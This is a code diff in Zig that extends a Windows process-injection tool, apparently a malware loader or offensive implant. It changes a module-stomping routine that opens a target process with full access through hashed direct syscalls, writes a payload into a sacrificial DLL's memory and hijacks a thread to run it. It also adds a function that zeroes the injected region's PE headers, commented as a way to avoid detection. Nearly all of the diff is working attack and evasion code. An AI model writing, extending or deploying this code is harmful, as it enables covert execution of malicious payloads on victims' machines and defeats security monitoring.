@@ -37,7 +37,7 @@ pub fn smartInject(payload: []const u8, process_name: []const u8) !void {
     }
 
     // 2. Perform Injection
-    try moduleStomping(target_pid.?, payload);
+    try moduleStomping(target_pid.?, payload, process_handle);
 
     // 3. Resume if spawned new
     if (spawned_new) {
@@ -62,6 +62,8 @@ fn spawnSuspendedProcess(name: []const u8) !struct { pid: u32, hProcess: common.
     if (pCPW(null, &name_u16, null, null, false, 0x00000004, null, null, &si, &pi) == 0) {
         return error.SpawnFailed;
     }
+
+    dbg("[Smart] Spawned PID: {d}, hProcess: 0x{X}, hThread: 0x{X}", .{ pi.dwProcessId, @intFromPtr(pi.hProcess), @intFromPtr(pi.hThread) });
 
     return .{ .pid = pi.dwProcessId, .hProcess = pi.hProcess.?, .hThread = pi.hThread.? };
 }
@@ -147,36 +149,43 @@ pub inline fn executeViaHeap(payload: []const u8) void {
 // Remote Injection Methods: Module Stomping
 // ===================================================================
 
-pub fn moduleStomping(target_pid: u32, payload: []const u8) !void {
+pub fn moduleStomping(target_pid: u32, payload: []const u8, existing_hProcess: ?common.HANDLE) !void {
     dbg("[Stomp] Initiating injection into PID: {d}", .{target_pid});
 
-    // 1. Open Target Process
-    var hProcess: ?common.HANDLE = null;
-    var obj_attr = defs.NTDLL.OBJECT_ATTRIBUTES{
-        .Length = @sizeOf(defs.NTDLL.OBJECT_ATTRIBUTES),
-        .RootDirectory = null,
-        .ObjectName = null,
-        .Attributes = 0,
-        .SecurityDescriptor = null,
-        .SecurityQualityOfService = null,
-    };
-    var client_id = defs.THREAD.CLIENT_ID{
-        .UniqueProcess = @ptrFromInt(target_pid),
-        .UniqueThread = null,
-    };
+    // 1. Open Target Process if not provided
+    var hProcess: ?common.HANDLE = existing_hProcess;
+    var owned_handle = false;
 
-    const open_status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTOPENPROCESS, .{
-        &hProcess,
-        @as(u32, 0x1FFFFF),
-        &obj_attr,
-        &client_id,
-    });
+    if (hProcess == null) {
+        var obj_attr = defs.NTDLL.OBJECT_ATTRIBUTES{
+            .Length = @sizeOf(defs.NTDLL.OBJECT_ATTRIBUTES),
+            .RootDirectory = null,
+            .ObjectName = null,
+            .Attributes = 0,
+            .SecurityDescriptor = null,
+            .SecurityQualityOfService = null,
+        };
+        var client_id = defs.THREAD.CLIENT_ID{
+            .UniqueProcess = @ptrFromInt(target_pid),
+            .UniqueThread = null,
+        };
 
-    if (open_status != 0 or hProcess == null) {
-        dbg("[Stomp] NtOpenProcess failed: 0x{X}", .{open_status});
-        return error.OpenProcessFailed;
+        const open_status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTOPENPROCESS, .{
+            &hProcess,
+            @as(u32, 0x1FFFFF),
+            &obj_attr,
+            &client_id,
+        });
+
+        if (open_status != 0 or hProcess == null) {
+            dbg("[Stomp] NtOpenProcess failed: 0x{X}", .{open_status});
+            return error.OpenProcessFailed;
+        }
+        owned_handle = true;
     }
-    defer _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTCLOSE, .{hProcess});
+    defer if (owned_handle) {
+        _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTCLOSE, .{hProcess});
+    };
 
     // 2. Find a sacrificial module via Memory Scanning
     dbg("[Stomp] Scanning memory for sacrificial DLL...", .{});
@@ -220,10 +229,51 @@ pub fn moduleStomping(target_pid: u32, payload: []const u8) !void {
 
     dbg("[Stomp] Payload written to memory.", .{});
 
-    // 4. Trigger Execution via Hijack
+    // 4. Scrub PE Headers to avoid detection
+    scrubHeaders(hProcess.?, target_addr);
+
+    // 5. Trigger Execution via Hijack
     try hijackProcessThread(target_pid, target_addr);
 
     dbg("[Stomp] Mission complete.", .{});
+}
+
+pub fn scrubHeaders(hProcess: common.HANDLE, base_addr: ?*anyopaque) void {
+    if (base_addr == null) return;
+    var region_size: usize = 1024; // Scrub first 1KB
+    var old_prot: u32 = 0;
+    var base = base_addr;
+
+    dbg("[Scrub] Clearing PE headers at 0x{X}", .{@intFromPtr(base_addr)});
+
+    // Change protection to RW
+    const status = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTPROTECTVIRTUALMEMORY, .{
+        hProcess,
+        &base,
+        &region_size,
+        @as(u32, 0x04), // PAGE_READWRITE
+        &old_prot,
+    });
+    if (status != 0) return;
+
+    // Zero out the first 1024 bytes
+    const zeros = [_]u8{0} ** 1024;
+    _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTWRITEVIRTUALMEMORY, .{
+        hProcess,
+        base_addr,
+        &zeros,
+        @as(usize, 1024),
+        @as(?*usize, null),
+    });
+
+    // Restore protection (usually to whatever it was, but we might have changed it to RX later anyway)
+    _ = syscalls.callSyscall(defs.HASHES.H_NTDLL, defs.HASHES.H_NTPROTECTVIRTUALMEMORY, .{
+        hProcess,
+        &base,
+        &region_size,
+        old_prot,
+        &old_prot,
+    });
 }
 
 fn findSacrificialMemory(hProcess: common.HANDLE, min_size: usize) !?*anyopaque {
